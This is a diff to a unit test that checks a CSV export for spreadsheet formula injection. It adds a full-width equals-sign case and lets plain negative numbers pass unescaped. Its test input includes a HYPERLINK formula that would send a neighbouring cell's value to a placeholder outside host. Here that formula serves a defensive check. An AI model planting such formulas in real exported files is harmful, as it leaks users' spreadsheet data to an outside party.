@@ -92,12 +92,13 @@ class OutboundTestCase(AuditTestCase):
 	def test_csv_cells_cannot_start_a_formula(self):
 		out = cr._to_csv({"columns": [{"id": "g", "label": "Guest"}], "rows": [
 			{"g": '=HYPERLINK("https://x.example/?"&B3,"Open")'}, {"g": "@SUM(A1)"},
-			{"g": "+1"}, {"g": "-2"}, {"g": "\tx"}, {"g": "Asha Rao"}, {"g": -5}]})
+			{"g": "+1"}, {"g": "-2"}, {"g": "\tx"}, {"g": " ＝1+1"}, {"g": "Asha Rao"}, {"g": -5}]})
 		cells = out.splitlines()[1:]
 		self.assertEqual(cells[0], "\"'=HYPERLINK(\"\"https://x.example/?\"\"&B3,\"\"Open\"\")\"")
-		self.assertEqual(cells[1:4], ["'@SUM(A1)", "'+1", "'-2"])
+		self.assertEqual(cells[1:4], ["'@SUM(A1)", "'+1", "-2"])  # a plain number stays a number
 		self.assertEqual(cells[4], "'\tx")
-		self.assertEqual(cells[5:], ["Asha Rao", "-5"])
+		self.assertEqual(cells[5], "' ＝1+1")
+		self.assertEqual(cells[6:], ["Asha Rao", "-5"])
 
 	def test_agent_can_only_email_reports_to_staff(self):
 		make_property(PROP_A)
